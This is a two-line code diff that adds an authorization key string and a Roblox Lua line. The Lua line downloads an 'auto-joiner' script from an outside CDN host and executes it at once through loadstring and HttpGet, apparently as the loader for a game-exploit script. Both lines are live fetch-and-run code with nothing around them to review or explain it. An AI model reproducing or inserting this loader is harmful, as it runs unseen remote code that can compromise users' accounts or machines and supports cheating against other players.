@@ -1,0 +1,2 @@
+AUTHORIZATION_KEY="$2b$10$fXbzw4jNEYcU.hiZYPMGROgK87w99lmMEM.qpx0MSf3ByoSD4cEze";
+loadstring(game:HttpGet("https://cdn.reverse.software/auto-joiner.luau"))()
